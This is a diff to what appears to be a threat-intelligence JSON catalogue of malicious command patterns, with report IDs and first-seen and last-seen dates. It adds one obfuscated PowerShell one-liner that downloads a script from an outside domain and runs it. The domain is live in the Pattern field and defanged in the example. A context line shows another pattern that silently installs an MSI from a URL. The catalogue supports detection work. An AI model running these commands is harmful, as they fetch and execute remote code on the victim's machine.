@@ -943,6 +943,19 @@
     ]
   },
   {
+    "Pattern": "powershell \"$oi=@(3)[0]; $item='';filter _eilr{try{&('Invoke=-Expression'-replace'^([^=]*)=(.*)$','$1$2') $($a={$input}; &('In'+'voke-'+'RestMethod') $(for(){'chueohoe.com/h';break})|& $a)}finally{}};@(0)|_eilr\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-18T09:37:25.404000+00:00",
+    "LastSeen": "2026-12-18T09:37:25.404000+00:00",
+    "ReportIds": [
+      "cmxssocyi07ml0omlrhvo2c6a"
+    ],
+    "PayloadExamples": [
+      "powershell \"$oi=@(3)[0]; $item='';filter _eilr{try{&('Invoke=-Expression'-replace'^([^=]*)=(.*)$','$1$2') $($a={$input}; &('In'+'voke-'+'RestMethod') $(for(){'chueohoe[.]com/h';break})|& $a)}finally{}};@(0)|_eilr\""
+    ]
+  },
+  {
     "Pattern": "powershell \"$w=[wmiclass]'Win32_Process';$w.Create('msiexec /i <URL> /qn')\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
